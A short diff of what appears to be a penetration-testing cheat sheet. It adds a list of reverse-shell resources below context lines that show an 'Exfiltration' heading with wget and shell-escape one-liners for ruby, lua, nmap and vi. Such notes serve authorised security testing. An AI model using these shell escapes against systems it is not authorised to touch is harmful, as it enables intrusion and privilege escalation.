@@ -1,3 +1,4 @@
+
 __Exfiltration__
 ```
 wget
@@ -104,6 +105,10 @@ ruby: exec "/bin/sh"
 lua: os.execute('/bin/sh')
 From within nmap -> !sh
 From within vi -> :!bash
+
+_Other shell resources_
+pentest monkey
+python-pty-shells
 ```
 
 
